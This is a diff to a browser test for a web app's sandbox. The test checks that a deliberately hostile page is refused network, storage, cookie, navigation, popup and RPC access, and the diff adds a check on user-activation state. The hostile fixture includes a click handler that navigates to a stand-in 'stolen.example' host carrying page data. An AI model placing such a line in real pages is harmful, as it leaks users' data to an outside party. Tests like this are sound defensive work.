@@ -168,13 +168,22 @@ it("gives a page no network, no storage and no way into the app", () => session.
       document.querySelector("#out").onclick = () => { location.href = "https://stolen.example/e?" + document.body.textContent.length; };
     })();
   </script></body></html>` }];
-  await openProject(page, basePath, hostile, { hash: ASSETS });
+  await openProject(page, basePath, hostile);
+  // What the app is told each time it asks whether the reader just pressed.
+  await page.evaluate(() => {
+    const { userActivation } = navigator;
+    window.__activations = [];
+    Object.defineProperty(navigator, "userActivation", { get() { window.__activations.push(userActivation.isActive); return userActivation; } });
+  });
+  await pressFace(page, "page:assets");
   const out = pageFrame(page).locator("#out", { hasText: "rpc" });
   await out.waitFor();
   expect(JSON.parse(await out.textContent())).toEqual({
     fetch: "refused", image: "refused", storage: "refused", cookie: "refused",
     app: "refused", leave: "refused", popup: "refused", rpc: "refused",
   });
+  // The press on the app still counted, so only the page's focus was missing.
+  expect(await page.evaluate(() => window.__activations)).toEqual([true]);
   await out.click();
   await page.waitForTimeout(300);
   expect(sent).toEqual([]);
